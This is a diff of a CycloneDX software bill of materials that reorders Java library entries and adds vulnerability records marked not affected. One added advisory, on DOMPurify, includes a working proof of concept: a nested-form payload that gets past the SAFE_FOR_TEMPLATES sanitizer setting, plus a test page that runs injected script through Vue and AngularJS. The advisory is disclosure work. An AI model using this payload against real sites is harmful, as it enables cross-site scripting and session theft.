+            "id": "BSD-3-Clause",
+            "url": "http://www.eclipse.org/org/documents/edl-v10.php"
+          }
+        }
+      ],
+      "purl": "pkg:maven/com.sun.xml.bind/jaxb-core@4.0.6",
+      "externalReferences": [
+        {
+          "type": "website",
+          "url": "https://eclipse-ee4j.github.io/jaxb-ri/"
         }
       ]
     },
@@ -2409,63 +2466,6 @@
         {
           "type": "vcs",
           "url": "https://github.com/eclipse-ee4j/jaxb-ri.git/jaxb-bundles/jaxb-core"
-        }
-      ]
-    },
-    {
-      "type": "library",
-      "bom-ref": "338a6ceb-a976-414d-8993-40e5c029a769",
-      "group": "com.sun.xml.bind",
-      "name": "jaxb-core",
-      "version": "4.0.6",
-      "scope": "required",
-      "hashes": [
-        {
-          "alg": "MD5",
-          "content": "3455169e66654fa6c709aac57a360751"
-        },
-        {
-          "alg": "SHA-1",
-          "content": "e3e1a6a8b0bb31c4304118a18bafa06cfb19a03c"
-        },
-        {
-          "alg": "SHA-256",
-          "content": "22b7e93e9e25cf1264fd436e0ffaa54bb05aa8b076acbee1a5325386cb8f80b8"
-        },
-        {
-          "alg": "SHA-384",
-          "content": "1be3963b6afcd1e12c350df8d8d129ffdb36659490ec03bd9008c56fbd43ae552b840155adedd565eb22935b9c7b8ed1"
-        },
-        {
-          "alg": "SHA-512",
-          "content": "aa39f015924e58b764bde81e1215e22fdb16e79b7b78b690710e5f409e310b223ed46bf8b624d7cf3a5b7ec4c73881c75c7f27838d25643028b24ce18cc78d85"
-        },
-        {
-          "alg": "SHA3-256",
-          "content": "5145ad5983b2fee768faf49cf3e57a874583aef2fc0b04441d9753f0b0c64e4e"
-        },
-        {
-          "alg": "SHA3-512",
-          "content": "11387c6438b691cc5884e6f1e281e69662ebc6888e56211a57a077fddf1f35e16570ae866f10b4cdb7907f39fc4f8eff182c583157ae26b6b8e815ff3e822d30"
-        },
-        {
-          "alg": "SHA3-384",
-          "content": "06cf554b13da9e7ec84a8e9a8c7c2b996a72c5423021a5ccd362580cb8fb835c3130a23c479877b94faf851617922d85"
-        }
-      ],
-      "licenses": [
-        {
-          "license": {
-            "id": "BSD-3-Clause",
-            "url": "http://www.eclipse.org/org/documents/edl-v10.php"
-          }
-        }
-      ],
-      "purl": "pkg:maven/com.sun.xml.bind/jaxb-core@4.0.6",
-      "externalReferences": [
-        {
-          "type": "website",
-          "url": "https://eclipse-ee4j.github.io/jaxb-ri/"
         }
       ]
     },
@@ -2913,6 +2913,63 @@
     },
     {
       "type": "library",
+      "bom-ref": "7074bc19-4569-4f52-882e-8d5dadb22756",
+      "group": "org.jsoup",
+      "name": "jsoup",
+      "version": "1.15.4",
+      "scope": "required",
+      "hashes": [
+        {
+          "alg": "MD5",
+          "content": "642bc7d013d5c950fbdf90d9bfffc246"
+        },
+        {
+          "alg": "SHA-1",
+          "content": "cd56eb47dcd4590ef6451f87e5ec33bddd1a9a51"
+        },
+        {
+          "alg": "SHA-256",
+          "content": "006830d0797710408de5589c18d864343c0ef1a3a0c603c9cb138c943b67d9a4"
+        },
+        {
+          "alg": "SHA-384",
+          "content": "fa81a6f2bd9e26b224cc646789e277e24cf2a2cbd28f8d1ca1c3c3c4ef902c30d1382bfb4740de32214cd23c5bb92898"
+        },
+        {
+          "alg": "SHA-512",
+          "content": "bd36ea804bd42c89c2fef8dae5dec1e4bb81c339d5994fbfbc6b9bed547ad258ae130d723659aa5ffffe7ed9d0957cc022df67ab56ab13385ee621b03d51569e"
+        },
+        {
+          "alg": "SHA3-256",
+          "content": "026debe59b49c73968281c2f4097919a0c0d9cd7308ab957953bcbf12514af2a"
+        },
+        {
+          "alg": "SHA3-512",
+          "content": "968e86134f47cb93258b51bf599e7e44f18436c57b2eb7146c298e7c27867f366ea9f7f6b0c37ab201720b4bee8ed88fd702a8363201e91811a951c1c95afa10"
+        },
+        {
+          "alg": "SHA3-384",
+          "content": "1f45d1fd18e44051320a55bbdfb754170fd4d38d4f950a441ab7a76bd5a58a5c6172729d384f42922bd6542a96c521b9"
+        }
+      ],
+      "licenses": [
+        {
+          "license": {
+            "name": "The MIT License",
+            "url": "https://jsoup.org/license"
+          }
+        }
+      ],
+      "purl": "pkg:maven/org.jsoup/jsoup@1.15.4",
+      "externalReferences": [
+        {
+          "type": "website",
+          "url": "https://jsoup.org/"
+        }
+      ]
+    },
+    {
+      "type": "library",
       "bom-ref": "ced7ae7d-befd-4205-b35d-b19759111900",
       "group": "org.jsoup",
       "name": "jsoup",
@@ -2973,63 +3030,6 @@
         {
           "type": "vcs",
           "url": "https://github.com/jhy/jsoup"
-        }
-      ]
-    },
-    {
-      "type": "library",
-      "bom-ref": "7074bc19-4569-4f52-882e-8d5dadb22756",
-      "group": "org.jsoup",
-      "name": "jsoup",
-      "version": "1.15.4",
-      "scope": "required",
-      "hashes": [
-        {
-          "alg": "MD5",
-          "content": "642bc7d013d5c950fbdf90d9bfffc246"
-        },
-        {
-          "alg": "SHA-1",
-          "content": "cd56eb47dcd4590ef6451f87e5ec33bddd1a9a51"
-        },
-        {
-          "alg": "SHA-256",
-          "content": "006830d0797710408de5589c18d864343c0ef1a3a0c603c9cb138c943b67d9a4"
-        },
-        {
-          "alg": "SHA-384",
-          "content": "fa81a6f2bd9e26b224cc646789e277e24cf2a2cbd28f8d1ca1c3c3c4ef902c30d1382bfb4740de32214cd23c5bb92898"
-        },
-        {
-          "alg": "SHA-512",
-          "content": "bd36ea804bd42c89c2fef8dae5dec1e4bb81c339d5994fbfbc6b9bed547ad258ae130d723659aa5ffffe7ed9d0957cc022df67ab56ab13385ee621b03d51569e"
-        },
-        {
-          "alg": "SHA3-256",
-          "content": "026debe59b49c73968281c2f4097919a0c0d9cd7308ab957953bcbf12514af2a"
-        },
-        {
-          "alg": "SHA3-512",
-          "content": "968e86134f47cb93258b51bf599e7e44f18436c57b2eb7146c298e7c27867f366ea9f7f6b0c37ab201720b4bee8ed88fd702a8363201e91811a951c1c95afa10"
-        },
-        {
-          "alg": "SHA3-384",
-          "content": "1f45d1fd18e44051320a55bbdfb754170fd4d38d4f950a441ab7a76bd5a58a5c6172729d384f42922bd6542a96c521b9"
-        }
-      ],
-      "licenses": [
-        {
-          "license": {
-            "name": "The MIT License",
-            "url": "https://jsoup.org/license"
-          }
-        }
-      ],
-      "purl": "pkg:maven/org.jsoup/jsoup@1.15.4",
-      "externalReferences": [
-        {
-          "type": "website",
-          "url": "https://jsoup.org/"
         }
       ]
     },
@@ -4444,63 +4444,6 @@
     },
     {
       "type": "library",
-      "bom-ref": "6449e2fc-df56-4bcf-b7e4-8c3a5e34ffe3",
-      "group": "org.springframework",
-      "name": "spring-core",
-      "version": "6.2.15",
-      "scope": "required",
-      "hashes": [
-        {
-          "alg": "MD5",
-          "content": "421274822a93c26847d04406d1567602"
-        },
-        {
-          "alg": "SHA-1",
-          "content": "f4744d35266cf76d71e284308f194fb513364ca2"
-        },
-        {
-          "alg": "SHA-256",
-          "content": "efebed60992aef00bfb88871e8ea590428425aa42d4cdbedcb88ca3e47cf05b0"
-        },
-        {
-          "alg": "SHA-384",
-          "content": "78b55748048d11255b5c4d1ef6d7c74b386699a77a7f84b11de5d1b05f38e37965afbd231685fa8b96b5d4b0b7992465"
-        },
-        {
-          "alg": "SHA-512",
-          "content": "0373214e5d6bc78de7998b5ea6b7ad9f662faa054ccc0c4812cd674a1b74b688f1da8a489c15a7fb3f31e742aae53eeddfe15508892e5677fd8583d8f26c4eff"
-        },
-        {
-          "alg": "SHA3-256",
-          "content": "97cc298f662116e1fed9fa82f76b5c66bc772a06caf5009eb98936a4cd8f6fb7"
-        },
-        {
-          "alg": "SHA3-512",
-          "content": "2e5ed3889ffeb40713afd56a514729dbde8d5ce0c42b1931496194aae49001f3bd80aae46b3fe48fe0ff959ac284ebf3c33d18763aca943c358eee27a3711365"
-        },
-        {
-          "alg": "SHA3-384",
-          "content": "4a0fe1e9efac47cd33302da15ddc2b3cda62de5b4a3e25c11db562f52f5a70c27ad7bf065df7d85d1861a361fa4afa57"
-        }
-      ],
-      "licenses": [
-        {
-          "license": {
-            "id": "Apache-2.0",
-            "url": "https://www.apache.org/licenses/LICENSE-2.0"
-          }
-        }
-      ],
-      "purl": "pkg:maven/org.springframework/spring-core@6.2.15",
-      "externalReferences": [
-        {
-          "type": "website",
-          "url": "https://github.com/spring-projects/spring-framework"
-        }
-      ]
-    },
-    {
-      "type": "library",
       "bom-ref": "7b1a28d4-5805-4c22-a1ec-80682baf2000",
       "group": "org.springframework",
       "name": "spring-core",
@@ -4560,6 +4503,63 @@
         },
         {
           "type": "vcs",
+          "url": "https://github.com/spring-projects/spring-framework"
+        }
+      ]
+    },
+    {
+      "type": "library",
+      "bom-ref": "6449e2fc-df56-4bcf-b7e4-8c3a5e34ffe3",
+      "group": "org.springframework",
+      "name": "spring-core",
+      "version": "6.2.15",
+      "scope": "required",
+      "hashes": [
+        {
+          "alg": "MD5",
+          "content": "421274822a93c26847d04406d1567602"
+        },
+        {
+          "alg": "SHA-1",
+          "content": "f4744d35266cf76d71e284308f194fb513364ca2"
+        },
+        {
+          "alg": "SHA-256",
+          "content": "efebed60992aef00bfb88871e8ea590428425aa42d4cdbedcb88ca3e47cf05b0"
+        },
+        {
+          "alg": "SHA-384",
+          "content": "78b55748048d11255b5c4d1ef6d7c74b386699a77a7f84b11de5d1b05f38e37965afbd231685fa8b96b5d4b0b7992465"
+        },
+        {
+          "alg": "SHA-512",
+          "content": "0373214e5d6bc78de7998b5ea6b7ad9f662faa054ccc0c4812cd674a1b74b688f1da8a489c15a7fb3f31e742aae53eeddfe15508892e5677fd8583d8f26c4eff"
+        },
+        {
+          "alg": "SHA3-256",
+          "content": "97cc298f662116e1fed9fa82f76b5c66bc772a06caf5009eb98936a4cd8f6fb7"
+        },
+        {
+          "alg": "SHA3-512",
+          "content": "2e5ed3889ffeb40713afd56a514729dbde8d5ce0c42b1931496194aae49001f3bd80aae46b3fe48fe0ff959ac284ebf3c33d18763aca943c358eee27a3711365"
+        },
+        {
+          "alg": "SHA3-384",
+          "content": "4a0fe1e9efac47cd33302da15ddc2b3cda62de5b4a3e25c11db562f52f5a70c27ad7bf065df7d85d1861a361fa4afa57"
+        }
+      ],
+      "licenses": [
+        {
+          "license": {
+            "id": "Apache-2.0",
+            "url": "https://www.apache.org/licenses/LICENSE-2.0"
+          }
+        }
+      ],
+      "purl": "pkg:maven/org.springframework/spring-core@6.2.15",
+      "externalReferences": [
+        {
+          "type": "website",
           "url": "https://github.com/spring-projects/spring-framework"
         }
       ]
@@ -4862,6 +4862,50 @@
     },
     {
       "type": "library",
+      "bom-ref": "9e075bac-7b86-4e3f-afa6-9f437f570dbb",
+      "group": "org.apache.ws.xmlschema",
+      "name": "xmlschema-core",
+      "version": "2.3.2",
+      "scope": "required",
+      "hashes": [
+        {
+          "alg": "MD5",
+          "content": "67a17743abad9de9b18ee4b491ac976e"
+        },
+        {
+          "alg": "SHA-1",
+          "content": "34aaf48b18ae47015001237e93b5f3f05f1ece55"
+        },
+        {
+          "alg": "SHA-256",
+          "content": "ef6ee27d7bd5fff4950c6737b68263ed63dd088f8ed5f04245be49a5f6a06590"
+        },
+        {
+          "alg": "SHA-384",
+          "content": "8cc8d00ef7cd5b76d191bfc408d0d03ce60c9346ff5a119cab605568e792cb9fc2fc8d24fec0fccd67f0b1c5377bcc07"
+        },
+        {
+          "alg": "SHA-512",
+          "content": "77b020063365eb4df1c9fd6628031d5de7261288921b016302736deffbe5f0427af8c22dfeb5e3efd3f792c1790bba1c38e61dc8be43ccaff3051f010cdb8327"
+        },
+        {
+          "alg": "SHA3-256",
+          "content": "2a25e8760f087f0e1bcd8dccaa9992174a6b98325ffed282dfa68395d2eac41d"
+        },
+        {
+          "alg": "SHA3-512",
+          "content": "55f0873589b3893f25f3cfdfdc61e2f83db1249ef615a62b4a1e69c2b86f18657a1f50929f39016d24293f1f1caba204d0864b1ee285e01fce4192becddf3fdb"
+        },
+        {
+          "alg": "SHA3-384",
+          "content": "21462cad6440441043ed928be70876ed7f42d6f8d1087acec746b31e7a8c6b9c5c5505b58e27107ce9228798feb33b21"
+        }
+      ],
+      "cpe": "cpe:2.3:a:apache:xmlschema:2.3.2:*:*:*:*:*:*:*",
+      "purl": "pkg:maven/org.apache.ws.xmlschema/xmlschema-core@2.3.2?type=bundle"
+    },
+    {
+      "type": "library",
       "bom-ref": "b7962ab9-c20a-49d6-8e82-22c2716d5232",
       "group": "org.apache.ws.xmlschema",
       "name": "xmlschema-core",
@@ -4922,50 +4966,6 @@
           "url": "https://gitbox.apache.org/repos/asf?p=ws-xmlschema.git;a=summary/xmlschema-core"
         }
       ]
-    },
-    {
-      "type": "library",
-      "bom-ref": "9e075bac-7b86-4e3f-afa6-9f437f570dbb",
-      "group": "org.apache.ws.xmlschema",
-      "name": "xmlschema-core",
-      "version": "2.3.2",
-      "scope": "required",
-      "hashes": [
-        {
-          "alg": "MD5",
-          "content": "67a17743abad9de9b18ee4b491ac976e"
-        },
-        {
-          "alg": "SHA-1",
-          "content": "34aaf48b18ae47015001237e93b5f3f05f1ece55"
-        },
-        {
-          "alg": "SHA-256",
-          "content": "ef6ee27d7bd5fff4950c6737b68263ed63dd088f8ed5f04245be49a5f6a06590"
-        },
-        {
-          "alg": "SHA-384",
-          "content": "8cc8d00ef7cd5b76d191bfc408d0d03ce60c9346ff5a119cab605568e792cb9fc2fc8d24fec0fccd67f0b1c5377bcc07"
-        },
-        {
-          "alg": "SHA-512",
-          "content": "77b020063365eb4df1c9fd6628031d5de7261288921b016302736deffbe5f0427af8c22dfeb5e3efd3f792c1790bba1c38e61dc8be43ccaff3051f010cdb8327"
-        },
-        {
-          "alg": "SHA3-256",
-          "content": "2a25e8760f087f0e1bcd8dccaa9992174a6b98325ffed282dfa68395d2eac41d"
-        },
-        {
-          "alg": "SHA3-512",
-          "content": "55f0873589b3893f25f3cfdfdc61e2f83db1249ef615a62b4a1e69c2b86f18657a1f50929f39016d24293f1f1caba204d0864b1ee285e01fce4192becddf3fdb"
-        },
-        {
-          "alg": "SHA3-384",
-          "content": "21462cad6440441043ed928be70876ed7f42d6f8d1087acec746b31e7a8c6b9c5c5505b58e27107ce9228798feb33b21"
-        }
-      ],
-      "cpe": "cpe:2.3:a:apache:xmlschema:2.3.2:*:*:*:*:*:*:*",
-      "purl": "pkg:maven/org.apache.ws.xmlschema/xmlschema-core@2.3.2?type=bundle"
     }
   ],
   "dependencies": [
@@ -4980,11 +4980,11 @@
       "dependsOn": []
     },
     {
-      "ref": "0ec176b1-9558-4adc-9e4c-186c8a3b48de",
+      "ref": "557c78c5-2ba6-4ad5-a123-5524fff61f18",
       "dependsOn": []
     },
     {
-      "ref": "557c78c5-2ba6-4ad5-a123-5524fff61f18",
+      "ref": "0ec176b1-9558-4adc-9e4c-186c8a3b48de",
       "dependsOn": []
     },
     {
@@ -5030,11 +5030,11 @@
       ]
     },
     {
-      "ref": "156dbe27-7856-44c7-999c-c8efd8c8f389",
+      "ref": "6a88ce77-6d99-4c31-a031-2f57f68838bd",
       "dependsOn": []
     },
     {
-      "ref": "6a88ce77-6d99-4c31-a031-2f57f68838bd",
+      "ref": "156dbe27-7856-44c7-999c-c8efd8c8f389",
       "dependsOn": []
     },
     {
@@ -5076,11 +5076,11 @@
       ]
     },
     {
-      "ref": "379ab461-b8c6-4eb9-a646-ca779c0bb302",
+      "ref": "13c66794-7ff7-4e4b-aa9f-589671fed39d",
       "dependsOn": []
     },
     {
-      "ref": "13c66794-7ff7-4e4b-aa9f-589671fed39d",
+      "ref": "379ab461-b8c6-4eb9-a646-ca779c0bb302",
       "dependsOn": []
     },
     {
@@ -5118,17 +5118,17 @@
       ]
     },
     {
-      "ref": "e0d90358-bcc8-4423-9bb1-6bb697b21503",
-      "dependsOn": [
-        "44c65535-0874-4be4-b1ce-8cb4d50f77f0",
-        "0ec176b1-9558-4adc-9e4c-186c8a3b48de"
-      ]
-    },
-    {
       "ref": "c9b1caff-077d-41da-be29-9d9b822ffb18",
       "dependsOn": [
         "5064d6ac-8f6b-40c8-be9f-fab93be55914",
         "557c78c5-2ba6-4ad5-a123-5524fff61f18"
+      ]
+    },
+    {
+      "ref": "e0d90358-bcc8-4423-9bb1-6bb697b21503",
+      "dependsOn": [
+        "44c65535-0874-4be4-b1ce-8cb4d50f77f0",
+        "0ec176b1-9558-4adc-9e4c-186c8a3b48de"
       ]
     },
     {
@@ -5142,11 +5142,11 @@
       "dependsOn": []
     },
     {
-      "ref": "73665f28-a595-4417-ab4e-c466b13f1226",
+      "ref": "b13e226e-7a3c-40c1-babf-0e43686d8e98",
       "dependsOn": []
     },
     {
-      "ref": "b13e226e-7a3c-40c1-babf-0e43686d8e98",
+      "ref": "73665f28-a595-4417-ab4e-c466b13f1226",
       "dependsOn": []
     },
     {
@@ -5158,23 +5158,23 @@
       "dependsOn": []
     },
     {
-      "ref": "6906feea-9d6a-4f3e-8798-0622c6257883",
-      "dependsOn": []
-    },
-    {
       "ref": "6ec419c5-05cf-4d1e-b412-ad1f6676edd2",
       "dependsOn": []
     },
     {
-      "ref": "babc0927-4a3b-447c-8373-a1b5309f2055",
-      "dependsOn": [
-        "6906feea-9d6a-4f3e-8798-0622c6257883"
-      ]
+      "ref": "6906feea-9d6a-4f3e-8798-0622c6257883",
+      "dependsOn": []
     },
     {
       "ref": "5ddd09f6-e816-4bab-841d-2057385ab8d0",
       "dependsOn": [
         "6ec419c5-05cf-4d1e-b412-ad1f6676edd2"
+      ]
+    },
+    {
+      "ref": "babc0927-4a3b-447c-8373-a1b5309f2055",
+      "dependsOn": [
+        "6906feea-9d6a-4f3e-8798-0622c6257883"
       ]
     },
     {
@@ -5185,11 +5185,11 @@
       ]
     },
     {
-      "ref": "06a315a8-b664-498b-aaa2-99ca29d9be0c",
+      "ref": "338a6ceb-a976-414d-8993-40e5c029a769",
       "dependsOn": []
     },
     {
-      "ref": "338a6ceb-a976-414d-8993-40e5c029a769",
+      "ref": "06a315a8-b664-498b-aaa2-99ca29d9be0c",
       "dependsOn": []
     },
     {
@@ -5236,11 +5236,11 @@
       "dependsOn": []
     },
     {
-      "ref": "ced7ae7d-befd-4205-b35d-b19759111900",
+      "ref": "7074bc19-4569-4f52-882e-8d5dadb22756",
       "dependsOn": []
     },
     {
-      "ref": "7074bc19-4569-4f52-882e-8d5dadb22756",
+      "ref": "ced7ae7d-befd-4205-b35d-b19759111900",
       "dependsOn": []
     },
     {
@@ -5379,11 +5379,11 @@
       ]
     },
     {
-      "ref": "6449e2fc-df56-4bcf-b7e4-8c3a5e34ffe3",
+      "ref": "7b1a28d4-5805-4c22-a1ec-80682baf2000",
       "dependsOn": []
     },
     {
-      "ref": "7b1a28d4-5805-4c22-a1ec-80682baf2000",
+      "ref": "6449e2fc-df56-4bcf-b7e4-8c3a5e34ffe3",
       "dependsOn": []
     },
     {
@@ -5417,11 +5417,11 @@
       "dependsOn": []
     },
     {
-      "ref": "b7962ab9-c20a-49d6-8e82-22c2716d5232",
+      "ref": "9e075bac-7b86-4e3f-afa6-9f437f570dbb",
       "dependsOn": []
     },
     {
-      "ref": "9e075bac-7b86-4e3f-afa6-9f437f570dbb",
+      "ref": "b7962ab9-c20a-49d6-8e82-22c2716d5232",
       "dependsOn": []
     }
   ],
@@ -8325,7 +8325,7 @@
       ],
       "description": "Request matchers created by EndpointRequest and PathRequest may not correctly handle paths with trailing slashes.\nThis may prevent security matching rules from having the intended effect and leave a path unintentionally unsecured.",
       "published": "2026-12-02T08:17:45Z",
-      "updated": "2026-12-02T19:26:40Z",
+      "updated": "2026-12-03T05:19:12Z",
       "analysis": {
         "state": "not_affected",
         "justification": "code_not_present",
@@ -10087,6 +10087,41 @@
         "state": "not_affected",
         "justification": "code_not_present",
         "detail": "Not applicable. Relates to features that are not present or not in use."
+      },
+      "affects": [
+        {
+          "ref": "a7ba04b6-2acb-4c02-9195-c2088fe5cb45"
+        }
+      ]
+    },
+    {
+      "id": "GHSA-549f-4rpc-3rw9",
+      "source": {
+        "name": "GITHUB",
+        "url": "https://github.com/advisories"
+      },
+      "ratings": [
+        {
+          "source": {
+            "name": "GITHUB",
+            "url": "https://github.com/advisories"
+          },
+          "score": 6.1,
+          "severity": "medium",
+          "method": "CVSSv31",
+          "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N"
+        }
+      ],
+      "cwes": [
+        79
+      ],
+      "description": "Spring MVC and WebFlux applications that obtain a data-binding Errors instance with HTML escaping enabled and then render field errors using the no-argument Errors.getFieldErrors() or Errors.getFieldError() accessors are vulnerable to arbitrary HTML/JavaScript code injection, potentially resulting in a reflected cross-site scripting (XSS) vulnerability.\n* Spring Framework 7.0.0 - 7.0.8\n* Spring Framework 6.2.0 - 6.2.19\n* Spring Framework 6.1.0 - 6.1.28\n* Spring Framework 6.0.0 - 6.0.30\n* Spring Framework 5.3.0 - 5.3.49\n* Spring Framework 5.2.25.RELEASE and earlier\n\n### Fixed Versions\n\nThe following versions contain fixes for CVE-2026-59281:\n\n| Spring Framework Version | Fixed Version | Availability |\n|---|---|---|\n| 7.0.0 – 7.0.8 | 7.0.9 | Open Source |\n| 6.2.0 – 6.2.19 | 6.2.20 | Enterprise Support Only |\n| 6.1.0 – 6.1.28 | 6.1.29 | Enterprise Support Only |\n| 6.0.0 – 6.0.30 | 6.0.31 | Enterprise Support Only |\n| 5.3.0 – 5.3.49 | 5.3.50 | Enterprise Support Only |\n| 5.2.25.RELEASE and earlier | 5.2.26 | Enterprise Support Only",
+      "published": "2026-08-27T21:31:39Z",
+      "updated": "2026-12-03T21:36:08Z",
+      "analysis": {
+        "state": "not_affected",
+        "justification": "code_not_present",
+        "detail": "Not applicable. The related feature leading to this vulnerability is not used."
       },
       "affects": [
         {
@@ -22341,6 +22376,86 @@
         "state": "not_affected",
         "justification": "code_not_reachable",
         "detail": "Not applicable as this is a transitive dependency only used for internally controlled markdown rendering."
+      },
+      "affects": [
+        {
+          "ref": "ba9c7e02-854b-4265-8467-ce59ad2a0715"
+        }
+      ]
+    },
+    {
+      "id": "GHSA-hrxw-jjj6-2g2j",
+      "source": {
+        "name": "GITHUB",
+        "url": "https://github.com/advisories"
+      },
+      "ratings": [
+        {
+          "source": {
+            "name": "GITHUB",
+            "url": "https://github.com/advisories"
+          },
+          "score": 7.6,
+          "severity": "high",
+          "vector": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:P/VC:H/VI:H/VA:L/SC:N/SI:N/SA:N"
+        }
+      ],
+      "cwes": [
+        79,
+        1336
+      ],
+      "description": "### Summary\n\nWith `SAFE_FOR_TEMPLATES: true`, DOMPurify 3.4.18 returns a string that contains no `{{` or `}}`, yet becomes a live `{{…}}` expression as soon as it is assigned to `innerHTML`. A template engine that compiles that DOM (verified with Vue 3 in-DOM templates and AngularJS 1.8.3) evaluates the attacker's expression, giving arbitrary JavaScript execution.\n\nThe attacker controls only the markup passed to `sanitize()`. The only configuration required is `SAFE_FOR_TEMPLATES: true`, which is a protective option used for its documented purpose.\n\nReproduced on DOMPurify 3.4.18 (npm `latest`) in Chromium 156, Firefox 157 and WebKit 27.2. The plain `{{…}}` case is still scrubbed correctly, so this is a gap in the existing protection.\n\n### Details\n\nSAFE_FOR_TEMPLATES is enforced in two places in `src/purify.ts`, and neither accounts for how the returned string is parsed a second time by the consumer.\n\n1. Per text node, during the walk (around line 2122):\n\n   ```ts\n   /* Sanitize element content to be template-safe */\n   if (SAFE_FOR_TEMPLATES && currentNode.nodeType === NODE_TYPE.text) {\n     const content = _stripTemplateExpressions(currentNode.textContent);\n     ...\n   ```\n\n2. After serialization, a tree scrub that only runs when the serialized output contains a marker (around line 2872):\n\n   ```ts\n   if (\n     SAFE_FOR_TEMPLATES &&\n     regExpTest(EXPRESSIONS.TMPL_MARKER_SERIALIZED, serializedHTML)\n   ) {\n     _scrubOwnCharacterData(body);\n     serializedHTML = WHOLE_DOCUMENT ? body.outerHTML : body.innerHTML;\n   }\n   ```\n\n   with `TMPL_MARKER_SERIALIZED = /{{|}}|\\${|<%|%>|&lt;%|%&gt;/` in `src/regexp.ts`.\n\nInput:\n\n```html\n<form><div>{</form><form>{constructor.constructor('alert(1)')()}</form>}\n```\n\nStep 1, first parse (inside DOMPurify). `</form>` clears the parser's form element pointer while the `<div>` is still open, so the second `<form>` is accepted as a child of the `<div>`. The tree has three separate text nodes, `{`, `{…}` and `}`, with an element between them. No single text node contains `{{` or `}}`, so the per-node scrub does nothing.\n\nStep 2, serialization:\n\n```html\n<form><div>{<form>{constructor.constructor('alert(1)')()}</form>}</div></form>\n```\n\nThe string contains no `{{` or `}}` (a `<form>` tag sits between the braces), so `TMPL_MARKER_SERIALIZED` does not match and the post-serialization scrub is skipped. Even if it ran, it works on the same tree, where the fragments are separate text nodes.\n\nStep 3, second parse (in the consumer). When this string is assigned to `innerHTML`, the HTML parser ignores the inner `<form>` start tag because a form is already open. The three fragments become adjacent and merge into one text node:\n\n```\n{{constructor.constructor('alert(1)')()}}\n```\n\nRoot cause: the guarantee is checked on DOMPurify's own tree and on the serialized string, but the output is not stable under a second parse. A nested `<form>` is a case where serialize-then-parse changes which text nodes are adjacent.\n\nSuggested direction:\n\n- After serialization, parse the output once more and run the text-node scrub on that tree, repeating until stable; or\n- under SAFE_FOR_TEMPLATES, remove a `<form>` nested inside another `<form>`, since it cannot survive a reparse; or\n- treat a lone `{` / `}` at a text-node boundary as unsafe when the neighbouring text across an element boundary starts or ends with a brace.\n\nA regression test for this shape would be worth adding; the current suite has none.\n\n### Proof of concept\n\nTested with DOMPurify 3.4.18 (npm `latest`), Vue 3.5.45 and AngularJS 1.8.3 on Chromium 156, Firefox 157 and WebKit 27.2.\n\nConfiguration: `{ SAFE_FOR_TEMPLATES: true }`, nothing else.\n\nMinimal check:\n\n```js\nconst clean = DOMPurify.sanitize(\n  \"<form><div>{</form><form>{constructor.constructor('alert(1)')()}</form>}\",\n  { SAFE_FOR_TEMPLATES: true }\n);\n// clean === \"<form><div>{<form>{constructor.constructor('alert(1)')()}</form>}</div></form>\"\n\nconst div = document.createElement('div');\ndiv.innerHTML = clean;\n// div.textContent === \"{{constructor.constructor('alert(1)')()}}\"  (single text node)\n```\n\nEnd-to-end: save as `poc.html` and open it in a browser.\n\n```html\n<!doctype html>\n<meta charset=\"utf-8\">\n<script src=\"https://unpkg.com/dompurify@3.4.18/dist/purify.js\"></script>\n<script src=\"https://unpkg.com/vue@3.5.45/dist/vue.global.prod.js\"></script>\n<script src=\"https://unpkg.com/angular@1.8.3/angular.min.js\"></script>\n<div id=\"vue-host\"><div class=\"comment\"></div></div>\n<div id=\"ng-host\"><div class=\"comment\"></div></div>\n<pre id=\"log\"></pre>\n<script>\n  const log = (m) => (document.getElementById('log').textContent += m + '\\n');\n  window.xss = (tag) => log('EXECUTED: ' + tag);\n  const cfg = { SAFE_FOR_TEMPLATES: true };\n  const wrap = (expr) => `<form><div>{</form><form>{${expr}}</form>}`;\n  log('DOMPurify ' + DOMPurify.version);\n\n  // Vue 3 (in-DOM template)\n  const cleanVue = DOMPurify.sanitize(wrap(`$emit.constructor('xss(\"vue\")')()`), cfg);\n  log('vue clean: ' + cleanVue);\n  document.querySelector('#vue-host .comment').innerHTML = cleanVue;\n  Vue.createApp({}).mount('#vue-host');\n\n  // AngularJS 1.8.3\n  const cleanNg = DOMPurify.sanitize(wrap(`constructor.constructor('xss(\"ng\")')()`), cfg);\n  log('ng clean : ' + cleanNg);\n  document.querySelector('#ng-host .comment').innerHTML = cleanNg;\n  angular.bootstrap(document.getElementById('ng-host'), []);\n</script>\n```\n\nExpected: the sanitized strings contain no live expression and nothing executes.\n\nActual, identical in all three browsers:\n\n```\nDOMPurify 3.4.18\nvue clean: <form><div>{<form>{$emit.constructor('xss(\"vue\")')()}</form>}</div></form>\nEXECUTED: vue\nng clean : <form><div>{<form>{constructor.constructor('xss(\"ng\")')()}</form>}</div></form>\nEXECUTED: ng\n```\n\nControl, same config: `<p>{{constructor.constructor('alert(1)')()}}</p>` returns `<p> </p>`.\n\nServer-side: with DOMPurify 3.4.18 on jsdom 27.0.1, the payload returns the same string, and parsing that string yields a single text node `{{constructor.constructor('alert(1)')()}}`.\n\n### Impact\n\nCross-site scripting through client-side template.\n\nAn attacker who can submit markup (a comment, a profile field, a rich-text message) gets arbitrary JavaScript execution in the page's origin for every user who views it: session theft, actions on behalf of the victim, and content manipulation.",
+      "published": "2026-12-03T23:56:52Z",
+      "updated": "2026-12-03T23:56:53Z",
+      "analysis": {
+        "state": "not_affected",
+        "justification": "code_not_present",
+        "detail": "Not applicable. The related feature leading to this vulnerability is not used."
+      },
+      "affects": [
+        {
+          "ref": "ba9c7e02-854b-4265-8467-ce59ad2a0715"
+        }
+      ]
+    },
+    {
+      "id": "GHSA-qm7q-q8h9-jg8q",
+      "source": {
+        "name": "GITHUB",
+        "url": "https://github.com/advisories"
+      },
+      "ratings": [
+        {
+          "source": {
+            "name": "GITHUB",
+            "url": "https://github.com/advisories"
+          },
+          "score": 6.1,
+          "severity": "medium",
+          "method": "CVSSv31",
+          "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N"
+        },
+        {
+          "source": {
+            "name": "GITHUB",
+            "url": "https://github.com/advisories"
+          },
+          "score": 5.1,
+          "severity": "medium",
+          "vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:A/VC:N/VI:N/VA:N/SC:L/SI:L/SA:N"
+        }
+      ],
+      "cwes": [
+        79,
+        1336
+      ],
